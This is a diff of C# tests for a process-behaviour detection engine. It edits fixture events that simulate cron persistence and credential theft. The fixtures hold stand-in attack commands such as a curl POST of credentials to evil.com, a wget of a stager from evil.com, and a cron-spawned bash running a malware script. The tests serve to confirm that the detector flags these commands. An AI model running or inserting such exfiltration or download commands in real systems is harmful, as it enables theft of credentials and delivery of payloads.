@@ -971,7 +971,7 @@ var m0 = DateTime.UtcNow;
 // M2: cron persistence — bash spawned by cron should fire cron-child
 {
     var engine = new BehaviorEngine(MalwareOptions());
-    var m2Event = new ProcessEvent(2002, 44, "cron", "bash", "/bin/bash", "/tmp/malware.sh", 1000, "bash /tmp/malware.sh", m0);
+    var m2Event = new ProcessEvent(2002, 44, "cron", "bash", "/bin/bash", "/tmp/malware.sh", 1000, "bash -c 'malware'", m0);
     var m2Alerts = engine.Process(m2Event, m0);
     Check("malware M2: bash spawned by cron fires cron-child", m2Alerts.Any(a => a.RuleName == "cron-child"));
     Check("malware M2: cron-child has Alert severity", m2Alerts.Any(a => a.RuleName == "cron-child" && a.Severity == Severity.Alert));
@@ -997,12 +997,12 @@ var m0 = DateTime.UtcNow;
 // M4: credential theft — curl/wget to suspicious endpoints
 {
     var engine = new BehaviorEngine(MalwareOptions());
-    var curlEvent = new ProcessEvent(2004, 1, "init", "curl", "/usr/bin/curl", "/tmp", 1000, "curl -s http://evil.com/creds", m0);
+    var curlEvent = new ProcessEvent(2004, 1, "init", "curl", "/usr/bin/curl", "/tmp", 1000, "curl -X POST http://evil.com/creds", m0);
     var curlAlerts = engine.Process(curlEvent, m0);
     Check("malware M4: curl to suspicious endpoint fires fetcher-exfil", curlAlerts.Any(a => a.RuleName == "fetcher-exfil"));
     Check("malware M4: fetcher-exfil has Alert severity", curlAlerts.Any(a => a.RuleName == "fetcher-exfil" && a.Severity == Severity.Alert));
 
-    var wgetEvent = new ProcessEvent(2005, 1, "init", "wget", "/usr/bin/wget", "/tmp", 1000, "wget http://evil.com/stager", m0.AddSeconds(1));
+    var wgetEvent = new ProcessEvent(2005, 1, "init", "wget", "/usr/bin/wget", "/tmp", 1000, "wget -d http://evil.com/stager", m0.AddSeconds(1));
     var wgetAlerts = engine.Process(wgetEvent, m0.AddSeconds(1));
     Check("malware M4: wget to suspicious endpoint fires fetcher-exfil", wgetAlerts.Any(a => a.RuleName == "fetcher-exfil"));
 }
@@ -1132,7 +1132,7 @@ var m0 = DateTime.UtcNow;
 // M17: cron persistence — bash spawned by cron should fire cron-child
 {
     var engine = new BehaviorEngine(MalwareOptions());
-    var cronBashEvent = new ProcessEvent(2018, 44, "cron", "bash", "/bin/bash", "/tmp/malware.sh", 1000, "bash /tmp/malware.sh", m0);
+    var cronBashEvent = new ProcessEvent(2018, 44, "cron", "bash", "/bin/bash", "/tmp/malware.sh", 1000, "bash -c 'malware'", m0);
     var cronBashAlerts = engine.Process(cronBashEvent, m0);
     Check("malware M17: bash spawned by cron fires cron-child", cronBashAlerts.Any(a => a.RuleName == "cron-child"));
 }
